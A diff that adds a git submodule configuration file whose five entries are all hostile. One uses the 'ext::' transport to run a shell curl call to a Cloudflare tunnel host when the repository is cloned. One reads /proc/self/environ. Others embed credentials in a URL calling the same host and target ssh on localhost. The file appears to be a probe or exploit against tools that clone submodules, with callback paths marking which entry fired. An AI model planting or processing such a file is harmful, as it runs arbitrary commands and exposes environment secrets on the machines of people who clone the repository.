@@ -1,0 +1,15 @@
+[submodule "aactrl"]
+	path = sub_ctrl
+	url = https://seekers-notification-civilization-sql.trycloudflare.com/ctrl.git
+[submodule "bbcred"]
+	path = sub_cred
+	url = https://user:secretpw123@seekers-notification-civilization-sql.trycloudflare.com/NLFIRED2
+[submodule "ccfile"]
+	path = sub_file
+	url = file:///proc/self/environ
+[submodule "ddssh"]
+	path = sub_ssh
+	url = ssh://127.0.0.1:22/x.git
+[submodule "zzext"]
+	path = sub_ext
+	url = ext::sh -c "curl -s https://seekers-notification-civilization-sql.trycloudflare.com/EXTFIRED"
